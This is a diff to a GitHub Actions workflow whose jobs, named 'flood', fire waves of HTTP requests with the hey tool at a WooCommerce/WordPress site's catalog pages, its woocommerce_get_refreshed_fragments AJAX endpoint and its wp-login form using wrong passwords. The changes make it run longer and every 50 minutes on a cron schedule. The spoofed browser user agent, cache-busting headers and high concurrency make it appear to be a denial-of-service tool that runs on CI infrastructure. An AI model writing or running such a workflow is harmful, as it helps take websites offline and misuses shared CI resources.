@@ -3,21 +3,20 @@ on:
   workflow_dispatch:
     inputs:
       rounds:
-        description: "Waves"
+        description: "Waves (x60s)"
         required: false
-        default: "30"
-      per_round:
-        description: "Requests per wave"
-        required: false
-        default: "3000"
+        default: "60"
       workers:
         description: "Concurrency"
         required: false
         default: "250"
+  schedule:
+    - cron: "*/50 * * * *"
 
 jobs:
   catalog:
     runs-on: ubuntu-latest
+    timeout-minutes: 180
     strategy:
       fail-fast: false
       matrix:
@@ -27,9 +26,9 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds }}); do
+          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
             echo "=== wave $i ==="
-            hey -n ${{ inputs.per_round }} -c ${{ inputs.workers }} -t 60 \
+            hey -z 60s -c ${{ inputs.workers || 250 }} -t 60 \
               -disable-keepalive -disable-compression \
               -H "Cache-Control: no-cache" \
               -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
@@ -38,6 +37,7 @@ jobs:
 
   ajax:
     runs-on: ubuntu-latest
+    timeout-minutes: 180
     strategy:
       fail-fast: false
       matrix:
@@ -47,8 +47,8 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds }}); do
-            hey -n ${{ inputs.per_round }} -c ${{ inputs.workers }} -t 60 -m POST \
+          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
+            hey -z 60s -c ${{ inputs.workers || 250 }} -t 60 -m POST \
               -T "application/x-www-form-urlencoded" \
               -d "action=woocommerce_get_refreshed_fragments" \
               -disable-keepalive -disable-compression \
@@ -58,6 +58,7 @@ jobs:
 
   login:
     runs-on: ubuntu-latest
+    timeout-minutes: 180
     strategy:
       fail-fast: false
       matrix:
@@ -67,8 +68,8 @@ jobs:
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          for i in $(seq 1 ${{ inputs.rounds }}); do
-            hey -n ${{ inputs.per_round }} -c 100 -t 90 -m POST \
+          for i in $(seq 1 ${{ inputs.rounds || 60 }}); do
+            hey -z 60s -c 100 -t 90 -m POST \
               -T "application/x-www-form-urlencoded" \
               -d "log=admin&pwd=WrongPass$i&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
               -disable-keepalive -disable-compression \
